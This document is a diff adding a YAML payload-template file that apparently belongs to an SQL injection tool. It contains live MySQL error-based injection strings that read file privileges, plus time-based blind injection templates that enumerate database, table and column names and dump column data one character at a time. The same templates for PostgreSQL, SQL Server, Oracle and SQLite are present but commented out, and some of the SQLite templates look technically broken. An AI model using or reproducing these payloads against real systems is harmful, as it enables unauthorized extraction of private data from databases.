@@ -1,0 +1,87 @@
+mysql:
+  error:
+    secure_file_priv: extractvalue(1,concat(0x5e,substr((select @@secure_file_priv),1),0x5e))#
+    File_priv: extractvalue(1,concat(0x5e,substr((select File_priv from mysql.user where user=substring_index(current_user(),'@',1)),1),0x5e))#
+  blind:
+    comment: '#'
+    sleep_func: sleep({sec})
+    if_gt: if({template}>{mid},{sleep},1)
+    if_eq: if({template}={val},{sleep},1)
+    db_len: length(database())
+    db_name: ascii(substr(database(),{pos},1))
+    tb_num: (select count(table_name) from information_schema.tables where table_schema='{db_name}')
+    tb_len: (select length(table_name) from information_schema.tables where table_schema='{db_name}' limit {n},1)
+    tb_name: ascii(substring((select table_name from information_schema.tables where table_schema='{db_name}' limit {n},1),{pos},1))
+    col_num: (select count(column_name) from information_schema.columns where table_schema='{db_name}' and table_name='{tb_name}')
+    col_len: (select length(column_name) from information_schema.columns where table_schema='{db_name}' and table_name='{tb_name}' limit {n},1)
+    col_name: (select ascii(substr(column_name,{pos},1)) from information_schema.columns where table_schema='{db_name}' and table_name='{tb_name}' limit {n},1)
+    data_len: (select length(group_concat({column})) from {tb_name})
+    col_data: (select ascii(substr(group_concat({column}),{pos},1)) from {tb_name})
+
+# postgresql:
+#   blind:
+#     comment: '--'
+#     sleep_func: "pg_sleep({sec})"
+#     if_gt: "case when {template}>{mid} then {sleep} else 1 end"
+#     if_eq: "case when {template}={val} then {sleep} else 1 end"
+#     db_len: length(current_database())
+#     db_name: ascii(substr(current_database(),{pos},1))
+#     tb_num: (select count(*) from information_schema.tables where table_schema=current_database())
+#     tb_len: (select length(table_name) from information_schema.tables where table_schema=current_database() limit 1 offset {n})
+#     tb_name: ascii(substr((select table_name from information_schema.tables where table_schema=current_database() limit 1 offset {n}),{pos},1))
+#     col_num: (select count(*) from information_schema.columns where table_schema=current_database() and table_name='{tb_name}')
+#     col_len: (select length(column_name) from information_schema.columns where table_schema=current_database() and table_name='{tb_name}' limit 1 offset {n})
+#     col_name: ascii(substr((select column_name from information_schema.columns where table_schema=current_database() and table_name='{tb_name}' limit 1 offset {n}),{pos},1))
+#     data_len: length((select string_agg({column}, ',') from {tb_name}))
+#     col_data: ascii(substr((select string_agg({column}, ',') from {tb_name}),{pos},1))
+
+# sqlserver:
+#   blind:
+#     comment: '--'
+#     sleep_func: "WAITFOR DELAY '00:00:{sec}'"
+#     if_gt: "if {template}>{mid} begin {sleep} end else 1"
+#     if_eq: "if {template}={val} begin {sleep} end else 1"
+#     db_len: len(db_name())
+#     db_name: ascii(substring(db_name(),{pos},1))
+#     tb_num: (select count(*) from sys.tables where type='U')
+#     tb_len: (select len(name) from sys.tables where type='U' and name not in (select top {n} name from sys.tables where type='U'))
+#     tb_name: ascii(substring((select top 1 name from sys.tables where type='U' and name not in (select top {n} name from sys.tables where type='U')),{pos},1))
+#     col_num: (select count(*) from sys.columns where object_id=object_id('{tb_name}'))
+#     col_len: (select len(name) from sys.columns where object_id=object_id('{tb_name}') and name not in (select top {n} name from sys.columns where object_id=object_id('{tb_name}')))
+#     col_name: ascii(substring((select top 1 name from sys.columns where object_id=object_id('{tb_name}') and name not in (select top {n} name from sys.columns where object_id=object_id('{tb_name}'))),{pos},1))
+#     data_len: len((select string_agg({column}, ',') within group (order by (select null)) from {tb_name}))
+#     col_data: ascii(substring((select string_agg({column}, ',') within group (order by (select null)) from {tb_name}),{pos},1))
+
+# oracle:
+#   blind:
+#     comment: '--'
+#     sleep_func: "DBMS_LOCK.SLEEP({sec})"
+#     if_gt: "case when {template}>{mid} then {sleep} else 1 end from dual"
+#     if_eq: "case when {template}={val} then {sleep} else 1 end from dual"
+#     db_len: length(sys_context('userenv','current_schema'))
+#     db_name: ascii(substr(sys_context('userenv','current_schema'),{pos},1))
+#     tb_num: (select count(*) from all_tables where owner=sys_context('userenv','current_schema'))
+#     tb_len: (select length(table_name) from (select table_name, rownum r from all_tables where owner=sys_context('userenv','current_schema')) where r={n+1})
+#     tb_name: ascii(substr((select table_name from (select table_name, rownum r from all_tables where owner=sys_context('userenv','current_schema')) where r={n+1}),{pos},1))
+#     col_num: (select count(*) from all_tab_columns where owner=sys_context('userenv','current_schema') and table_name='{tb_name}')
+#     col_len: (select length(column_name) from (select column_name, rownum r from all_tab_columns where owner=sys_context('userenv','current_schema') and table_name='{tb_name}') where r={n+1})
+#     col_name: ascii(substr((select column_name from (select column_name, rownum r from all_tab_columns where owner=sys_context('userenv','current_schema') and table_name='{tb_name}') where r={n+1}),{pos},1))
+#     data_len: length((select listagg({column}, ',') within group (order by 1) from {tb_name}))
+#     col_data: ascii(substr((select listagg({column}, ',') within group (order by 1) from {tb_name}),{pos},1))
+
+# sqlite:
+#   blind:
+#     comment: '#'
+#     sleep_func: "sleep({sec})"
+#     if_gt: "case when {template}>{mid} then {sleep} else 1 end"
+#     if_eq: "case when {template}={val} then {sleep} else 1 end"
+#     db_len: length((select schema_name from sqlite_schema limit 1))
+#     db_name: ascii(substr((select schema_name from sqlite_schema limit 1),{pos},1))
+#     tb_num: (select count(*) from sqlite_schema where type='table')
+#     tb_len: (select length(name) from sqlite_schema where type='table' limit {n},1)
+#     tb_name: ascii(substr((select name from sqlite_schema where type='table' limit {n},1),{pos},1))
+#     col_num: (select count(*) from pragma_table_info('{tb_name}'))
+#     col_len: (select length(name) from pragma_table_info('{tb_name}') limit {n},1)
+#     col_name: ascii(substr((select name from pragma_table_info('{tb_name}') limit {n},1),{pos},1))
+#     data_len: length((select group_concat({column}) from {tb_name}))
+#     col_data: ascii(substr((select group_concat({column}) from {tb_name}),{pos},1))
